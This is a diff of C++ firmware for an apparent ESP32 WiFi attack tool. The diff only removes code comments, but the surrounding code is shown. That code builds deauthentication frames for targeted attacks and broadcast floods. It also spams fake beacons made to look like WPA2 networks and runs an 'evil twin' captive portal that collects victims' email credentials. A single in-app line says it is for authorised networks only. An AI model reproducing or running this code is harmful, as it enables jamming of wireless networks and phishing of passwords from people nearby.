@@ -57,9 +57,9 @@ void fillRandomBssid(uint8_t mac[6]) {
 
 void buildDeauth(uint8_t frame[26], const uint8_t bssid[6], const uint8_t destination[6],
                  uint16_t sequence) {
-    frame[0] = 0xC0;  // deauth
+    frame[0] = 0xC0;  
     frame[1] = 0x00;
-    frame[2] = 0x00;  // duration
+    frame[2] = 0x00;  
     frame[3] = 0x00;
     std::memcpy(frame + 4, destination, 6);
     std::memcpy(frame + 10, bssid, 6);
@@ -67,13 +67,13 @@ void buildDeauth(uint8_t frame[26], const uint8_t bssid[6], const uint8_t destin
     const uint16_t control = static_cast<uint16_t>((sequence & 0x0FFF) << 4);
     frame[22] = static_cast<uint8_t>(control & 0xFF);
     frame[23] = static_cast<uint8_t>(control >> 8);
-    frame[24] = 7;  // reason: class 3 frame from nonassociated station
+    frame[24] = 7;  
     frame[25] = 0;
 }
 
-// Template beacon completo (109 byte, adattato dal modulo 2.x/Bruce):
-// header, timestamp, interval, capability, SSID 32 byte, rates, DS e RSN.
-// Il RSN IE fa apparire gli SSID come WPA2 e i telefoni li mostrano meglio.
+
+
+
 constexpr size_t kBeaconTemplateLen = 109;
 const uint8_t kBeaconTemplate[kBeaconTemplateLen] = {
     0x80, 0x00, 0x00, 0x00,
@@ -172,7 +172,7 @@ int chooseBeaconSeconds() {
     }
 }
 
-// --- Portale: credenziali solo in RAM, mai su SD o NVS. ---
+
 
 struct Credential {
     char email[64];
@@ -425,9 +425,9 @@ void showCapturedCredentials() {
     secureZero(captured, sizeof(captured));
 }
 
-}  // namespace
+}  
 
-// --- Attacchi ---
+
 
 void runDeauthTarget() {
     drawScanning("WiFi Attacks");
@@ -489,7 +489,7 @@ void runDeauthFlood() {
             }
             currentChannel = channel;
 
-            // Deauth broadcast generico: copre anche BSSID non osservati.
+            
             uint8_t randomBssid[6];
             fillRandomBssid(randomBssid);
             buildDeauth(frame, randomBssid, kBroadcast, static_cast<uint16_t>(sequence++));
@@ -595,7 +595,7 @@ void runBeaconSpam() {
     const uint32_t start = millis();
     uint32_t lastDraw = start - 1000;
 
-    // Promiscuo come nel 2.x: aiuta il driver a inoltrare i management raw.
+    
     esp_wifi_set_promiscuous(true);
     esp_wifi_set_channel(1, WIFI_SECOND_CHAN_NONE);
     const char* lastSsid = names[0];
@@ -624,7 +624,7 @@ void runBeaconSpam() {
         }
         ++frameIndex;
 
-        // Come il 2.x: stesso canale per 8 frame, poi hop 1..11.
+        
         if ((frameIndex % 8) == 0) {
             currentChannel = static_cast<uint8_t>(currentChannel % 11 + 1);
             esp_wifi_set_channel(currentChannel, WIFI_SECOND_CHAN_NONE);
@@ -701,7 +701,7 @@ void portalOne(const Network& target) {
         if (err == ESP_OK) {
             err = esp_wifi_start();
         }
-        // Alcuni domini regolatori non permettono il canale scelto.
+        
         if (err != ESP_OK && activeChannel != 6) {
             esp_wifi_stop();
             activeChannel = 6;
@@ -890,7 +890,7 @@ void attackDeauth(const Network& target) {
                  "!Solo reti proprie o autorizzate."},
                 "ESC = interrompi", display::C(display::T_err));
         }
-        delay(50);  // circa 20 frame al secondo
+        delay(50);  
     }
 
     const uint32_t elapsed = (millis() - start) / 1000;
@@ -911,4 +911,4 @@ void attackEvilTwinPortal(const Network& target) {
     portalOne(target);
 }
 
-}  // namespace orbit_wifi
+}  
